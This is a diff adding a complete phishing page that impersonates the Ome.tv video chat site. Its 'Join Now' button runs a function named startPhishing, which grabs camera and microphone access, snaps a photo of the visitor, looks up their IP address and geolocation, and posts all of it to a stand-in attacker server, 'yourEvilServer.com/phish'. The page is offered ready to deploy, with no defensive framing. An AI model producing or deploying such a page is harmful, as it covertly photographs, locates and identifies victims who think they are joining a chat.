@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Ome.tv - Room</title>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <style>
+    body { background: #000; color: #fff; font-family: Arial, sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; }
+    #roomId { font-size: 24px; margin: 20px 0; }
+    button { padding: 15px 30px; font-size: 20px; background: #000; color: #ff4444; border: none; cursor: pointer; }
+    h1 { color: #ff4444; }
+  </style>
+</head>
+<body>
+  <h1>🔥 Ome.tv - Video Chat 🔥</h1>
+  <div id="roomId">Join Room: <strong>https://ome.tv/room/xxxxxx</strong></div>
+  <button onclick="startPhishing()">Join Now</button>
+
+  <script>
+    const roomId = "XXXXXX"; // Replace with your random ID
+    document.getElementById('roomId').innerText = `Join Room: <strong>https://ome.tv/room/${roomId}</strong>`;
+
+    async function startPhishing() {
+      // Request camera/microphone
+      const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+      const video = document.createElement('video');
+      video.srcObject = stream;
+      video.play();
+
+      // Capture photo
+      const canvas = document.createElement('canvas');
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0);
+      const photo = canvas.toDataURL();
+
+      // Get IP and location
+      const ipResponse = await fetch('https://api.ipify.org?format=json');
+      const ipData = await ipResponse.json();
+      navigator.geolocation.getCurrentPosition(pos => {
+        fetch('https://yourEvilServer.com/phish', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            photo: photo,
+            ip: ipData.ip,
+            location: pos.coords
+          })
+        });
+      });
+    }
+  </script>
+</body>
+</html>
